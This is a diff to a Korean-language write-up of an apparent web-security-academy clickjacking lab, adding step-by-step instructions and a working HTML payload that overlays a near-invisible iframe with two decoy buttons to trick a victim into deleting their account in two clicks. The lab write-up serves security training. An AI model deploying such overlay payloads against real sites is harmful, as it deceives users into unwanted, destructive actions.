@@ -12,8 +12,26 @@
 
 ## 풀이
 
-두 개의 유인 요소를 각 단계 버튼 위치에 배치해 연속 클릭을 유도.
+계정 삭제가 2단계(삭제 버튼 → 확인 "Yes")라 클릭 2번을 각각 다른 위치에 유도한다.
+
+1. 대상에 로그인하고 계정 페이지를 연다.
+2. 익스플로잇 서버 body에 투명 iframe + 미끼 2개를 올린다:
+
+```html
+<style>
+iframe { position:relative; width:500px; height:700px; opacity:0.0001; z-index:2; }
+.firstClick, .secondClick { position:absolute; top:330px; left:50px; z-index:1; }
+.secondClick { top:285px; left:225px; }
+</style>
+<div class="firstClick">Test me first</div>
+<div class="secondClick">Test me next</div>
+<iframe src="YOUR-LAB-ID.web-security-academy.net/my-account"></iframe>
+```
+
+3. 처음에는 `opacity:0.1`로 두고 `firstClick`을 "Delete account" 버튼에, `secondClick`을 확인 페이지의 "Yes"에 맞춘 뒤, 제출용으로 `opacity:0.0001`로 낮춘다.
+4. 저장 후 피해자에게 전달 — 피해자가 두 미끼를 차례로 클릭하면 계정이 삭제된다.
 
 ## 포인트
 
-- 다단계 동작은 각 단계마다 겹침 요소가 필요하다.
+- 다단계 동작은 각 단계 버튼 위치에 미끼를 겹쳐 연속 클릭을 유도한다.
+- `opacity`를 아주 낮춰 iframe을 사실상 투명하게 만들되, 정렬은 먼저 보이는 상태로 맞춘 뒤 낮춘다.
